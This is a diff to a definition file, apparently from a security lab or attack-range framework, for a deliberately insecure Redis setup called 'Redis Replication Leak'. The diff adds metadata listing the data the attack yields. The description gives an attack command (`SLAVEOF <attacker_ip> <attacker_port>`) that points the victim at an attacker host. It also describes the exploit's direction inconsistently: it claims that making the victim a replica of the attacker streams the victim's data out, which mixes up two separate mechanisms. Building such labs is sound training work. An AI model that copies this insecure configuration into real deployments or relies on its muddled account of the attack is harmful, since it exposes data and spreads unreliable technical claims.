@@ -3,6 +3,15 @@ id: redis_replication_leak
 description: Configures Redis with no authentication, bound to 0.0.0.0, and protected-mode disabled, allowing an attacker-controlled host to register as a rogue replica and pull all keys from the Redis master via the replication protocol.
 required_vars: []
 requires_service: redis
+loot:
+  version: 1
+  owns: {service: service}
+  consumes: []
+  yields:
+    - id: replicated_data
+      kind: knowledge
+      formats: [text]
+      source: service
 ---
 # Atom: Redis Replication Leak (Rogue Replica)
 Redis replication requires no authentication handshake when `requirepass` is absent and `protected-mode` is off. An attacker who can reach the Redis port can issue `SLAVEOF <attacker_ip> <attacker_port>` (or `REPLICAOF` in newer Redis), causing the victim Redis to connect back to the attacker's listener and stream all key-value data in full. This attack (sometimes called "Redis Rogue Server") leaks the entire dataset without triggering authentication.
